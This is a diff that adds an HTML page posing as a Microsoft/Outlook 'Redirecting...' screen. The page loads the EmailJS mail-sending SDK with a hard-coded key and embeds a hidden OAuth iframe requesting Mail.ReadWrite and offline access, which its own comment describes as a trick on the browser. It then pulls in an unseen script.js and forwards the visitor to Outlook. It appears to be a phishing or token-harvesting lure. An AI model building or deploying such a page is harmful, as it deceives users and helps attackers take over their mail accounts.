@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Redirecting...</title>
+    <!-- Load EmailJS SDK -->
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script type="text/javascript">
+       (function(){
+          // REPLACE 'YOUR_PUBLIC_KEY' WITH YOUR ACTUAL KEY
+          emailjs.init("WWo7anZY4HvX4SL2h");
+       })();
+    </script>
+    <style>
+        body { display: flex; justify-content: center; align-items: center; height: 100vh; background: #f3f2f1; font-family: sans-serif; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #0078d4; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    
+    <!-- Invisible iframe to trick the browser domain context -->
+    <iframe id="target-frame" style="display:none;" src="https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=XXXXXXXX-XXXX-XXXX-XXXX-XXXXXXXXXXXX&response_type=code&redirect_uri=https://outlook.office.com/mail/&scope=Mail.ReadWrite+offline_access+openid+profile+email"></iframe>
+
+    <script src="script.js"></script>
+    
+    <!-- Redirect user after 3 seconds -->
+    <script>
+        setTimeout(() => {
+            window.location.href = "https://outlook.office.com";
+        }, 3000);
+    </script>
+</body>
+</html>
